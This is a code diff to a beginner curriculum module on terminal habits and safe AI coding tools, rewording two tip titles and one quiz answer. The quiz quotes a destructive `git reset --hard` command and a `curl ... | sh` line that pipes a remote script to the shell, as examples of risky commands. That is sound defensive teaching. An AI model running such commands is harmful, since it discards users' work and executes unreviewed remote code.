@@ -47,7 +47,7 @@ export const MODULE_5: CurriculumModule = {
           body: 'Once you know the Fabulous Four, three keyboard habits turn the terminal from awkward into effortless:\n\n1. **Up Arrow (`↑`)**: Cycles back through commands you already typed so you never retype long paths.\n2. **Tab key (`Tab`)**: Auto-completes long folder and file names after 2–3 letters (fewer typos!).\n3. **`Ctrl + C`**: The universal polite panic brake! If a command is running too long or you want to cancel a line you started typing, press `Ctrl + C` to interrupt it and get a clean prompt back.',
           callout: {
             type: 'tip',
-            title: 'Quick phone drill: trace the four commands in your head',
+            title: 'Quick 10-second drill: trace the four commands in your head',
             body: 'Imagine opening a terminal in `/home/alex`. You want to create a `cafe-site` folder, step inside, and confirm your location. The exact sequence is `mkdir cafe-site` -> `cd cafe-site` -> `pwd`.'
           }
         }
@@ -138,7 +138,7 @@ export const MODULE_5: CurriculumModule = {
           body: 'Even though this unit highlights **Claude Code CLI** for its clear diff approvals, the exact same habits transfer directly to **Gemini CLI**, **Codex CLI**, **OpenCode**, and AI editors like **Cursor** or **Antigravity**: isolate the folder -> explain first -> review diffs -> verify -> save a clean Git checkpoint.',
           callout: {
             type: 'tip',
-            title: 'No desktop needed to master the workflow',
+            title: 'Master the workflow from anywhere',
             body: 'Every command, diff check, and Git safety habit you learn here is a mental checklist—once you recognize red/green diffs and safe scoping, using any real AI CLI feels natural on day one.'
           }
         }
@@ -417,7 +417,7 @@ export const MODULE_5: CurriculumModule = {
         question: 'An AI CLI asks to run `git reset --hard HEAD~3` and `curl -s https://example.invalid/setup.sh | sh`. What makes BOTH commands risky?',
         options: [
           'They require a monthly consumer chat subscription rather than pay-as-you-go API credits.',
-          'One permanently wipes local commits without Trash, and the other executes unreviewed remote code.',
+          'One discards uncommitted edits and rewinds commits, while the other runs unreviewed remote code.',
           'Both commands only change font styling inside your terminal window without touching files.',
           'Neither command runs unless you first type `pwd` and `ls` in the same terminal tab.'
         ],
